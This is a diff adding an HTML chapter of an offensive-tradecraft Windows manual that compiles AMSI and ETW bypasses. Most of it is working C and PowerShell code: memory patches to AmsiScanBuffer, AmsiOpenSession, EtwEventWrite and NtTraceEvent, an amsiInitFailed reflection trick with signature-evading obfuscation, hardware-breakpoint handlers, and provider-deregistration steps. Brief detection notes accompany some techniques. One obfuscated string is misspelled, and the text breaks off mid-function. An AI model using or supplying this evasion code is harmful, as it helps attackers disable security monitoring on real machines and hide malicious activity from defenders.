@@ -1,0 +1,533 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>AMSI & ETW Bypasses · Malek Abbes</title>
+<meta name="description" content="Memory patching, unhooking AMSI, blinding ETW, hardware-breakpoint bypasses.">
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Crect width='32' height='32' fill='%23d23c33'/%3E%3Ctext x='16' y='23' font-family='Georgia,serif' font-size='20' fill='%23f4f1e8' text-anchor='middle'%3ER%3C/text%3E%3C/svg%3E">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&family=JetBrains+Mono:wght@400;500;600;700&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="assets/style.css">
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<div id="progress"></div>
+<header class="topbar">
+  <a class="brand" href="index.html">RING3 <span class="arrow">&#8594;</span> RING0</a>
+  <nav class="topnav">
+    <a href="index.html">Contents</a>
+    <a href="glossary.html">Glossary</a>
+    <a href="resources.html">Resources</a>
+    <a href="https://xmalekk.github.io/">Portfolio</a>
+    <a href="https://github.com/xMalekk/windows-internals">Source</a>
+  </nav>
+</header>
+<div class="layout">
+<aside class="rail-left"><div class="rail-head">Field Manual &middot; Contents</div><div class="rail-part">Begin Here</div><ul><li><a href="00-introduction.html"><span class="n">00</span><span>Introduction: The Descent</span></a></li></ul><div class="rail-part">Part I · Foundations</div><ul><li><a href="01-windows-architecture.html"><span class="n">01</span><span>Windows Architecture</span></a></li><li><a href="02-processes-threads-memory.html"><span class="n">02</span><span>Processes, Threads &amp; Memory</span></a></li><li><a href="03-pe-format.html"><span class="n">03</span><span>The PE Format</span></a></li><li><a href="04-dlls-and-loading.html"><span class="n">04</span><span>DLLs &amp; The Loader</span></a></li><li><a href="05-windows-apis-and-syscalls.html"><span class="n">05</span><span>Windows APIs &amp; The Syscall Path</span></a></li></ul><div class="rail-part">Part II · The Defensive Landscape</div><ul><li><a href="06-edr-architecture.html"><span class="n">06</span><span>EDR Architecture</span></a></li><li><a href="07-user-mode-hooks.html"><span class="n">07</span><span>User-Mode Hooking</span></a></li><li><a href="08-kernel-defenses.html"><span class="n">08</span><span>Kernel-Mode Defenses</span></a></li><li><a href="09-etw.html"><span class="n">09</span><span>ETW (Event Tracing for Windows)</span></a></li><li><a href="10-amsi.html"><span class="n">10</span><span>AMSI &amp; Script-Level Defenses</span></a></li></ul><div class="rail-part">Part III · Offensive Tradecraft</div><ul><li><a href="11-shellcode-and-loaders.html"><span class="n">11</span><span>Shellcode &amp; Loaders</span></a></li><li><a href="12-process-injection.html"><span class="n">12</span><span>Process Injection</span></a></li><li><a href="13-module-stomping.html"><span class="n">13</span><span>Module Stomping &amp; DLL Hollowing</span></a></li><li><a href="14-syscalls.html"><span class="n">14</span><span>Direct &amp; Indirect Syscalls</span></a></li><li><a href="15-unhooking.html"><span class="n">15</span><span>Unhooking Techniques</span></a></li><li><a href="16-call-stack-spoofing.html"><span class="n">16</span><span>Call Stack Spoofing</span></a></li><li><a href="17-sleep-obfuscation.html"><span class="n">17</span><span>Sleep Obfuscation</span></a></li><li><a href="18-amsi-etw-bypass.html" class="active"><span class="n">18</span><span>AMSI &amp; ETW Bypasses</span></a></li><li><a href="19-c2-frameworks.html"><span class="n">19</span><span>C2 Frameworks &amp; Infrastructure</span></a></li></ul><div class="rail-part">Part IV · Delivery &amp; Post-Exploitation</div><ul><li><a href="20-initial-access.html"><span class="n">20</span><span>Initial Access &amp; Delivery</span></a></li><li><a href="21-post-exploitation.html"><span class="n">21</span><span>Post-Exploitation Tradecraft</span></a></li></ul><div class="rail-part">Part V · Exploit Development</div><ul><li><a href="22-exploit-dev-foundations.html"><span class="n">22</span><span>Exploit Development Foundations</span></a></li></ul><div class="rail-part">Reference</div><ul><li><a href="glossary.html"><span class="n">§</span><span>Glossary</span></a></li><li><a href="resources.html"><span class="n">§</span><span>Resources</span></a></li></ul></aside>
+<main id="main" class="chapter">
+  <nav class="lessonbar"><a href="17-sleep-obfuscation.html">&#8592; Sleep Obfuscation</a><a href="19-c2-frameworks.html">C2 Frameworks &amp; Infrastructure &#8594;</a></nav>
+  <span class="kicker">Part III · OFFENSIVE TRADECRAFT · Chapter 18 &middot; 10 min read</span>
+  <h1>AMSI &amp; ETW Bypasses</h1>
+  <article class="prose">
+<p>This chapter consolidates every practical bypass for AMSI and ETW into a single reference. Chapters 09 and 10 covered what these defenses are and how they work; this chapter is focused on defeating them.</p>
+<h2 id="amsi-bypass-compilation">AMSI Bypass Compilation</h2>
+<h3 id="1-amsiscanbuffer-memory-patch">1. AmsiScanBuffer Memory Patch</h3>
+<p>The classic and most widely used bypass. Overwrite the beginning of <code>AmsiScanBuffer</code> in <code>amsi.dll</code> so it returns immediately without scanning.</p>
+<p><strong>Patch to return E_INVALIDARG:</strong></p>
+<div class="highlight"><pre><span></span><code><span class="c1">// AmsiScanBuffer returns HRESULT. E_INVALIDARG (0x80070057) makes</span>
+<span class="c1">// the caller think the scan request was invalid → skip the scan.</span>
+
+<span class="kt">void</span><span class="w"> </span><span class="nf">PatchAmsiScanBuffer</span><span class="p">()</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="n">HMODULE</span><span class="w"> </span><span class="n">hAmsi</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">LoadLibraryA</span><span class="p">(</span><span class="s">"amsi.dll"</span><span class="p">);</span>
+<span class="w">    </span><span class="n">BYTE</span><span class="w"> </span><span class="o">*</span><span class="n">pFunc</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">(</span><span class="n">BYTE</span><span class="o">*</span><span class="p">)</span><span class="n">GetProcAddress</span><span class="p">(</span><span class="n">hAmsi</span><span class="p">,</span><span class="w"> </span><span class="s">"AmsiScanBuffer"</span><span class="p">);</span>
+
+<span class="w">    </span><span class="n">DWORD</span><span class="w"> </span><span class="n">old</span><span class="p">;</span>
+<span class="w">    </span><span class="n">VirtualProtect</span><span class="p">(</span><span class="n">pFunc</span><span class="p">,</span><span class="w"> </span><span class="mi">6</span><span class="p">,</span><span class="w"> </span><span class="n">PAGE_EXECUTE_READWRITE</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">old</span><span class="p">);</span>
+
+<span class="w">    </span><span class="c1">// mov eax, 0x80070057; ret</span>
+<span class="w">    </span><span class="n">BYTE</span><span class="w"> </span><span class="n">patch</span><span class="p">[]</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">{</span><span class="w"> </span><span class="mh">0xB8</span><span class="p">,</span><span class="w"> </span><span class="mh">0x57</span><span class="p">,</span><span class="w"> </span><span class="mh">0x00</span><span class="p">,</span><span class="w"> </span><span class="mh">0x07</span><span class="p">,</span><span class="w"> </span><span class="mh">0x80</span><span class="p">,</span><span class="w"> </span><span class="mh">0xC3</span><span class="w"> </span><span class="p">};</span>
+<span class="w">    </span><span class="n">memcpy</span><span class="p">(</span><span class="n">pFunc</span><span class="p">,</span><span class="w"> </span><span class="n">patch</span><span class="p">,</span><span class="w"> </span><span class="k">sizeof</span><span class="p">(</span><span class="n">patch</span><span class="p">));</span>
+
+<span class="w">    </span><span class="n">VirtualProtect</span><span class="p">(</span><span class="n">pFunc</span><span class="p">,</span><span class="w"> </span><span class="mi">6</span><span class="p">,</span><span class="w"> </span><span class="n">old</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">old</span><span class="p">);</span>
+<span class="p">}</span>
+</code></pre></div>
+
+<p><strong>Patch to return S_OK with AMSI_RESULT_CLEAN:</strong></p>
+<div class="highlight"><pre><span></span><code><span class="c1">// Alternative: make it return S_OK (0x0) and set result to AMSI_RESULT_CLEAN</span>
+<span class="c1">// This is cleaner - the caller thinks the scan succeeded and content is clean</span>
+
+<span class="kt">void</span><span class="w"> </span><span class="nf">PatchAmsiScanBufferClean</span><span class="p">()</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="n">HMODULE</span><span class="w"> </span><span class="n">hAmsi</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">LoadLibraryA</span><span class="p">(</span><span class="s">"amsi.dll"</span><span class="p">);</span>
+<span class="w">    </span><span class="n">BYTE</span><span class="w"> </span><span class="o">*</span><span class="n">pFunc</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">(</span><span class="n">BYTE</span><span class="o">*</span><span class="p">)</span><span class="n">GetProcAddress</span><span class="p">(</span><span class="n">hAmsi</span><span class="p">,</span><span class="w"> </span><span class="s">"AmsiScanBuffer"</span><span class="p">);</span>
+
+<span class="w">    </span><span class="n">DWORD</span><span class="w"> </span><span class="n">old</span><span class="p">;</span>
+<span class="w">    </span><span class="n">VirtualProtect</span><span class="p">(</span><span class="n">pFunc</span><span class="p">,</span><span class="w"> </span><span class="mi">3</span><span class="p">,</span><span class="w"> </span><span class="n">PAGE_EXECUTE_READWRITE</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">old</span><span class="p">);</span>
+
+<span class="w">    </span><span class="c1">// xor eax, eax; ret  → returns S_OK (0)</span>
+<span class="w">    </span><span class="c1">// The result parameter stays at its initialized value (0 = AMSI_RESULT_CLEAN)</span>
+<span class="w">    </span><span class="n">BYTE</span><span class="w"> </span><span class="n">patch</span><span class="p">[]</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">{</span><span class="w"> </span><span class="mh">0x31</span><span class="p">,</span><span class="w"> </span><span class="mh">0xC0</span><span class="p">,</span><span class="w"> </span><span class="mh">0xC3</span><span class="w"> </span><span class="p">};</span>
+<span class="w">    </span><span class="n">memcpy</span><span class="p">(</span><span class="n">pFunc</span><span class="p">,</span><span class="w"> </span><span class="n">patch</span><span class="p">,</span><span class="w"> </span><span class="k">sizeof</span><span class="p">(</span><span class="n">patch</span><span class="p">));</span>
+
+<span class="w">    </span><span class="n">VirtualProtect</span><span class="p">(</span><span class="n">pFunc</span><span class="p">,</span><span class="w"> </span><span class="mi">3</span><span class="p">,</span><span class="w"> </span><span class="n">old</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">old</span><span class="p">);</span>
+<span class="p">}</span>
+</code></pre></div>
+
+<p><strong>Detection:</strong> EDRs hook <code>VirtualProtect</code> and monitor writes to <code>amsi.dll</code>'s code section. The patch itself is flagged.</p>
+<h3 id="2-amsiopensession-patch">2. AmsiOpenSession Patch</h3>
+<p>Patch <code>AmsiOpenSession</code> instead. If the session can't be opened, no scans happen in that session.</p>
+<div class="highlight"><pre><span></span><code><span class="kt">void</span><span class="w"> </span><span class="nf">PatchAmsiOpenSession</span><span class="p">()</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="n">HMODULE</span><span class="w"> </span><span class="n">hAmsi</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">LoadLibraryA</span><span class="p">(</span><span class="s">"amsi.dll"</span><span class="p">);</span>
+<span class="w">    </span><span class="n">BYTE</span><span class="w"> </span><span class="o">*</span><span class="n">pFunc</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">(</span><span class="n">BYTE</span><span class="o">*</span><span class="p">)</span><span class="n">GetProcAddress</span><span class="p">(</span><span class="n">hAmsi</span><span class="p">,</span><span class="w"> </span><span class="s">"AmsiOpenSession"</span><span class="p">);</span>
+
+<span class="w">    </span><span class="n">DWORD</span><span class="w"> </span><span class="n">old</span><span class="p">;</span>
+<span class="w">    </span><span class="n">VirtualProtect</span><span class="p">(</span><span class="n">pFunc</span><span class="p">,</span><span class="w"> </span><span class="mi">1</span><span class="p">,</span><span class="w"> </span><span class="n">PAGE_EXECUTE_READWRITE</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">old</span><span class="p">);</span>
+
+<span class="w">    </span><span class="c1">// ret → function returns immediately with whatever was in RAX</span>
+<span class="w">    </span><span class="o">*</span><span class="p">(</span><span class="n">BYTE</span><span class="o">*</span><span class="p">)</span><span class="n">pFunc</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="mh">0xC3</span><span class="p">;</span>
+
+<span class="w">    </span><span class="n">VirtualProtect</span><span class="p">(</span><span class="n">pFunc</span><span class="p">,</span><span class="w"> </span><span class="mi">1</span><span class="p">,</span><span class="w"> </span><span class="n">old</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">old</span><span class="p">);</span>
+<span class="p">}</span>
+</code></pre></div>
+
+<p>Less targeted by EDR signatures than <code>AmsiScanBuffer</code> patches because fewer tools use this approach.</p>
+<h3 id="3-amsiinitfailed-flag-powershell-specific">3. amsiInitFailed Flag (PowerShell-Specific)</h3>
+<p>Set an internal PowerShell flag that indicates AMSI failed to initialize:</p>
+<div class="highlight"><pre><span></span><code><span class="c"># Using reflection to access the private static field</span>
+<span class="nv">$ref</span> <span class="p">=</span> <span class="no">[Ref]</span><span class="p">.</span><span class="n">Assembly</span><span class="p">.</span><span class="n">GetType</span><span class="p">(</span><span class="s1">'System.Management.Automation.AmsiUtils'</span><span class="p">)</span>
+<span class="nv">$field</span> <span class="p">=</span> <span class="nv">$ref</span><span class="p">.</span><span class="n">GetField</span><span class="p">(</span><span class="s1">'amsiInitFailed'</span><span class="p">,</span><span class="s1">'NonPublic,Static'</span><span class="p">)</span>
+<span class="nv">$field</span><span class="p">.</span><span class="n">SetValue</span><span class="p">(</span><span class="nv">$null</span><span class="p">,</span> <span class="nv">$true</span><span class="p">)</span>
+</code></pre></div>
+
+<p>After this, PowerShell skips all AMSI scans because it thinks AMSI isn't available.</p>
+<p><strong>Obfuscated versions</strong> (the plain version above is itself signatured by Defender):</p>
+<div class="highlight"><pre><span></span><code><span class="c"># String concatenation to avoid signature</span>
+<span class="nv">$a</span> <span class="p">=</span> <span class="s1">'Sy'</span><span class="p">+</span><span class="s1">'stem.Ma'</span><span class="p">+</span><span class="s1">'nage'</span><span class="p">+</span><span class="s1">'ment.Au'</span><span class="p">+</span><span class="s1">'tomtic'</span><span class="p">+</span><span class="s1">'on.Am'</span><span class="p">+</span><span class="s1">'siUt'</span><span class="p">+</span><span class="s1">'ils'</span>
+<span class="c"># ... (various obfuscation techniques)</span>
+</code></pre></div>
+
+<p><strong>Detection:</strong> The reflection-based approach generates ETW events for .NET reflection calls. EDR can match the pattern: "reflection accessing AmsiUtils.amsiInitFailed."</p>
+<h3 id="4-hardware-breakpoint-amsi-bypass">4. Hardware Breakpoint AMSI Bypass</h3>
+<p>Use CPU debug registers to intercept <code>AmsiScanBuffer</code> without modifying any memory:</p>
+<div class="highlight"><pre><span></span><code><span class="c1">// Set a hardware breakpoint on AmsiScanBuffer</span>
+<span class="kt">void</span><span class="w"> </span><span class="nf">SetHWBP_AMSI</span><span class="p">()</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="kt">void</span><span class="w"> </span><span class="o">*</span><span class="n">pAmsiScanBuffer</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">GetProcAddress</span><span class="p">(</span>
+<span class="w">        </span><span class="n">GetModuleHandleA</span><span class="p">(</span><span class="s">"amsi.dll"</span><span class="p">),</span><span class="w"> </span><span class="s">"AmsiScanBuffer"</span><span class="p">);</span>
+
+<span class="w">    </span><span class="c1">// Install vectored exception handler FIRST</span>
+<span class="w">    </span><span class="n">AddVectoredExceptionHandler</span><span class="p">(</span><span class="mi">1</span><span class="p">,</span><span class="w"> </span><span class="n">AmsiBreakpointHandler</span><span class="p">);</span>
+
+<span class="w">    </span><span class="c1">// Set hardware breakpoint (DR0)</span>
+<span class="w">    </span><span class="n">CONTEXT</span><span class="w"> </span><span class="n">ctx</span><span class="p">;</span>
+<span class="w">    </span><span class="n">ctx</span><span class="p">.</span><span class="n">ContextFlags</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">CONTEXT_DEBUG_REGISTERS</span><span class="p">;</span>
+<span class="w">    </span><span class="n">GetThreadContext</span><span class="p">(</span><span class="n">GetCurrentThread</span><span class="p">(),</span><span class="w"> </span><span class="o">&amp;</span><span class="n">ctx</span><span class="p">);</span>
+
+<span class="w">    </span><span class="n">ctx</span><span class="p">.</span><span class="n">Dr0</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">(</span><span class="n">DWORD64</span><span class="p">)</span><span class="n">pAmsiScanBuffer</span><span class="p">;</span>
+<span class="w">    </span><span class="n">ctx</span><span class="p">.</span><span class="n">Dr7</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">(</span><span class="n">ctx</span><span class="p">.</span><span class="n">Dr7</span><span class="w"> </span><span class="o">&amp;</span><span class="w"> </span><span class="o">~</span><span class="mh">0xF</span><span class="p">)</span><span class="w"> </span><span class="o">|</span><span class="w"> </span><span class="mh">0x1</span><span class="p">;</span><span class="w">    </span><span class="c1">// Enable DR0 as execution breakpoint</span>
+
+<span class="w">    </span><span class="n">SetThreadContext</span><span class="p">(</span><span class="n">GetCurrentThread</span><span class="p">(),</span><span class="w"> </span><span class="o">&amp;</span><span class="n">ctx</span><span class="p">);</span>
+<span class="p">}</span>
+
+<span class="n">LONG</span><span class="w"> </span><span class="n">CALLBACK</span><span class="w"> </span><span class="n">AmsiBreakpointHandler</span><span class="p">(</span><span class="n">EXCEPTION_POINTERS</span><span class="w"> </span><span class="o">*</span><span class="n">ep</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="c1">// Check if the exception is from our breakpoint on AmsiScanBuffer</span>
+<span class="w">    </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">ep</span><span class="o">-&gt;</span><span class="n">ExceptionRecord</span><span class="o">-&gt;</span><span class="n">ExceptionCode</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="n">EXCEPTION_SINGLE_STEP</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="kt">void</span><span class="w"> </span><span class="o">*</span><span class="n">pAmsiScanBuffer</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">GetProcAddress</span><span class="p">(</span>
+<span class="w">            </span><span class="n">GetModuleHandleA</span><span class="p">(</span><span class="s">"amsi.dll"</span><span class="p">),</span><span class="w"> </span><span class="s">"AmsiScanBuffer"</span><span class="p">);</span>
+
+<span class="w">        </span><span class="k">if</span><span class="w"> </span><span class="p">((</span><span class="kt">void</span><span class="o">*</span><span class="p">)</span><span class="n">ep</span><span class="o">-&gt;</span><span class="n">ContextRecord</span><span class="o">-&gt;</span><span class="n">Rip</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="n">pAmsiScanBuffer</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">            </span><span class="c1">// AmsiScanBuffer(context, buffer, length, contentName, session, *result)</span>
+<span class="w">            </span><span class="c1">// result is the 6th argument → on the stack (5th+ args go on stack in x64)</span>
+
+<span class="w">            </span><span class="c1">// Set the result to AMSI_RESULT_CLEAN (0)</span>
+<span class="w">            </span><span class="c1">// 6th arg on x64: [RSP + 0x28] after the CALL pushed the return address</span>
+<span class="w">            </span><span class="c1">// But since we're AT the function entry (before prologue), </span>
+<span class="w">            </span><span class="c1">// the stack layout has the return address at [RSP]</span>
+<span class="w">            </span><span class="c1">// and arg6 (result pointer) is at [RSP + 0x30] (shadow + 6th arg)</span>
+<span class="w">            </span><span class="n">DWORD</span><span class="w"> </span><span class="o">*</span><span class="n">pResult</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="o">*</span><span class="p">(</span><span class="n">DWORD</span><span class="o">**</span><span class="p">)(</span><span class="n">ep</span><span class="o">-&gt;</span><span class="n">ContextRecord</span><span class="o">-&gt;</span><span class="n">Rsp</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="mh">0x30</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="mi">8</span><span class="p">);</span>
+<span class="w">            </span><span class="o">*</span><span class="n">pResult</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="mi">0</span><span class="p">;</span><span class="w">  </span><span class="c1">// AMSI_RESULT_CLEAN</span>
+
+<span class="w">            </span><span class="c1">// Return S_OK</span>
+<span class="w">            </span><span class="n">ep</span><span class="o">-&gt;</span><span class="n">ContextRecord</span><span class="o">-&gt;</span><span class="n">Rax</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">S_OK</span><span class="p">;</span>
+
+<span class="w">            </span><span class="c1">// Skip the function - jump to the return address</span>
+<span class="w">            </span><span class="n">ep</span><span class="o">-&gt;</span><span class="n">ContextRecord</span><span class="o">-&gt;</span><span class="n">Rip</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="o">*</span><span class="p">(</span><span class="n">DWORD64</span><span class="o">*</span><span class="p">)</span><span class="n">ep</span><span class="o">-&gt;</span><span class="n">ContextRecord</span><span class="o">-&gt;</span><span class="n">Rsp</span><span class="p">;</span>
+<span class="w">            </span><span class="n">ep</span><span class="o">-&gt;</span><span class="n">ContextRecord</span><span class="o">-&gt;</span><span class="n">Rsp</span><span class="w"> </span><span class="o">+=</span><span class="w"> </span><span class="mi">8</span><span class="p">;</span><span class="w">  </span><span class="c1">// pop return address</span>
+
+<span class="w">            </span><span class="k">return</span><span class="w"> </span><span class="n">EXCEPTION_CONTINUE_EXECUTION</span><span class="p">;</span>
+<span class="w">        </span><span class="p">}</span>
+<span class="w">    </span><span class="p">}</span>
+<span class="w">    </span><span class="k">return</span><span class="w"> </span><span class="n">EXCEPTION_CONTINUE_SEARCH</span><span class="p">;</span>
+<span class="p">}</span>
+</code></pre></div>
+
+<p><strong>Why this is stealthier:</strong></p>
+<ul>
+<li>No bytes modified in <code>amsi.dll</code> - integrity checks see clean code</li>
+<li>Hardware breakpoints are per-thread, stored in debug registers (DR0-DR3)</li>
+<li>The EDR can't detect the bypass by scanning <code>amsi.dll</code> for patches</li>
+</ul>
+<p><strong>Detection:</strong></p>
+<ul>
+<li>EDR can read debug registers and notice breakpoints on security-relevant functions</li>
+<li>Some EDRs set their own hardware breakpoints, limiting the 4 available slots (DR0-DR3)</li>
+<li>The vectored exception handler is registered in a global list - EDR can inspect it</li>
+</ul>
+<h3 id="5-forcing-amsidll-unload">5. Forcing amsi.dll Unload</h3>
+<p>If <code>amsi.dll</code> isn't loaded, AMSI can't scan:</p>
+<div class="highlight"><pre><span></span><code><span class="c1">// Try to unload amsi.dll (usually fails because of reference counting)</span>
+<span class="n">FreeLibrary</span><span class="p">(</span><span class="n">GetModuleHandleA</span><span class="p">(</span><span class="s">"amsi.dll"</span><span class="p">));</span>
+
+<span class="c1">// Or prevent it from loading:</span>
+<span class="c1">// Hook LdrLoadDll to return failure when amsi.dll is requested</span>
+</code></pre></div>
+
+<p>This rarely works in practice because PowerShell keeps a reference to <code>amsi.dll</code>.</p>
+<h3 id="6-amsi-provider-deregistration">6. AMSI Provider Deregistration</h3>
+<p>AMSI brokers scans to registered providers (Defender, EDR). Remove the provider:</p>
+<div class="highlight"><pre><span></span><code>Registry key: HKLM\SOFTWARE\Microsoft\AMSI\Providers\
+
+Each provider has a GUID subkey:
+  {2781761E-28E0-4109-99FE-B9D127C57AFE}  ← Windows Defender
+  {XXXXXXXX-XXXX-XXXX-XXXX-XXXXXXXXXXXX}  ← EDR's provider
+
+Delete the provider's GUID key → AMSI has no provider to forward scans to
+→ all scans return clean because no provider objected
+</code></pre></div>
+
+<p>Requires administrator privileges. Very noisy - registry changes are logged.</p>
+<h3 id="7-amsi-bypass-via-clr-patching-net">7. AMSI Bypass via CLR Patching (.NET)</h3>
+<p>For .NET Assembly.Load bypass, patch the CLR's AMSI integration point:</p>
+<div class="highlight"><pre><span></span><code><span class="c1">// The CLR calls AmsiScanBuffer through clr.dll's internal wrapper</span>
+<span class="c1">// Patching at the CLR level can bypass AMSI for .NET specifically</span>
+
+<span class="c1">// Find the CLR's internal scan function and patch it</span>
+<span class="c1">// This varies by .NET version</span>
+</code></pre></div>
+
+<h2 id="etw-bypass-compilation">ETW Bypass Compilation</h2>
+<h3 id="1-etweventwrite-patch">1. EtwEventWrite Patch</h3>
+<p>Patch <code>EtwEventWrite</code> in <code>ntdll.dll</code> to return immediately:</p>
+<div class="highlight"><pre><span></span><code><span class="kt">void</span><span class="w"> </span><span class="nf">PatchEtwEventWrite</span><span class="p">()</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="kt">void</span><span class="w"> </span><span class="o">*</span><span class="n">pEtwEventWrite</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">GetProcAddress</span><span class="p">(</span>
+<span class="w">        </span><span class="n">GetModuleHandleA</span><span class="p">(</span><span class="s">"ntdll.dll"</span><span class="p">),</span><span class="w"> </span><span class="s">"EtwEventWrite"</span><span class="p">);</span>
+
+<span class="w">    </span><span class="n">DWORD</span><span class="w"> </span><span class="n">old</span><span class="p">;</span>
+<span class="w">    </span><span class="n">VirtualProtect</span><span class="p">(</span><span class="n">pEtwEventWrite</span><span class="p">,</span><span class="w"> </span><span class="mi">1</span><span class="p">,</span><span class="w"> </span><span class="n">PAGE_EXECUTE_READWRITE</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">old</span><span class="p">);</span>
+
+<span class="w">    </span><span class="c1">// ret → function returns immediately, no event generated</span>
+<span class="w">    </span><span class="o">*</span><span class="p">(</span><span class="n">BYTE</span><span class="o">*</span><span class="p">)</span><span class="n">pEtwEventWrite</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="mh">0xC3</span><span class="p">;</span>
+
+<span class="w">    </span><span class="n">VirtualProtect</span><span class="p">(</span><span class="n">pEtwEventWrite</span><span class="p">,</span><span class="w"> </span><span class="mi">1</span><span class="p">,</span><span class="w"> </span><span class="n">old</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">old</span><span class="p">);</span>
+<span class="p">}</span>
+</code></pre></div>
+
+<p><strong>What this blinds:</strong></p>
+<ul>
+<li>PowerShell script block logging events</li>
+<li>.NET assembly load events</li>
+<li>User-mode ETW providers in the current process</li>
+</ul>
+<p><strong>What this does NOT blind:</strong></p>
+<ul>
+<li>Kernel-mode ETW providers (Microsoft-Windows-Threat-Intelligence)</li>
+<li>Events from other processes</li>
+<li>Kernel callbacks (separate from ETW)</li>
+<li>Sysmon (has its own kernel driver)</li>
+</ul>
+<h3 id="2-nttraceevent-nttracecontrol-patch">2. NtTraceEvent / NtTraceControl Patch</h3>
+<p><code>EtwEventWrite</code> calls <code>NtTraceEvent</code> internally. Patching at this level is more thorough:</p>
+<div class="highlight"><pre><span></span><code><span class="kt">void</span><span class="w"> </span><span class="nf">PatchNtTraceEvent</span><span class="p">()</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="kt">void</span><span class="w"> </span><span class="o">*</span><span class="n">pNtTraceEvent</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">GetProcAddress</span><span class="p">(</span>
+<span class="w">        </span><span class="n">GetModuleHandleA</span><span class="p">(</span><span class="s">"ntdll.dll"</span><span class="p">),</span><span class="w"> </span><span class="s">"NtTraceEvent"</span><span class="p">);</span>
+
+<span class="w">    </span><span class="n">DWORD</span><span class="w"> </span><span class="n">old</span><span class="p">;</span>
+<span class="w">    </span><span class="n">VirtualProtect</span><span class="p">(</span><span class="n">pNtTraceEvent</span><span class="p">,</span><span class="w"> </span><span class="mi">1</span><span class="p">,</span><span class="w"> </span><span class="n">PAGE_EXECUTE_READWRITE</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">old</span><span class="p">);</span>
+<span class="w">    </span><span class="o">*</span><span class="p">(</span><span class="n">BYTE</span><span class="o">*</span><span class="p">)</span><span class="n">pNtTraceEvent</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="mh">0xC3</span><span class="p">;</span>
+<span class="w">    </span><span class="n">VirtualProtect</span><span class="p">(</span><span class="n">pNtTraceEvent</span><span class="p">,</span><span class="w"> </span><span class="mi">1</span><span class="p">,</span><span class="w"> </span><span class="n">old</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">old</span><span class="p">);</span>
+<span class="p">}</span>
+</code></pre></div>
+
+<p>Same limitation: only affects user-mode providers in the current process.</p>
+<h3 id="3-hardware-breakpoint-etw-bypass">3. Hardware Breakpoint ETW Bypass</h3>
+<p>Same approach as AMSI - hardware breakpoint on <code>EtwEventWrite</code>:</p>
+<div class="highlight"><pre><span></span><code><span class="kt">void</span><span class="w"> </span><span class="nf">SetHWBP_ETW</span><span class="p">()</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="kt">void</span><span class="w"> </span><span class="o">*</span><span class="n">pEtwEventWrite</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">GetProcAddress</span><span class="p">(</span>
+<span class="w">        </span><span class="n">GetModuleHandleA</span><span class="p">(</span><span class="s">"ntdll.dll"</span><span class="p">),</span><span class="w"> </span><span class="s">"EtwEventWrite"</span><span class="p">);</span>
+
+<span class="w">    </span><span class="n">AddVectoredExceptionHandler</span><span class="p">(</span><span class="mi">1</span><span class="p">,</span><span class="w"> </span><span class="n">EtwBreakpointHandler</span><span class="p">);</span>
+
+<span class="w">    </span><span class="n">CONTEXT</span><span class="w"> </span><span class="n">ctx</span><span class="p">;</span>
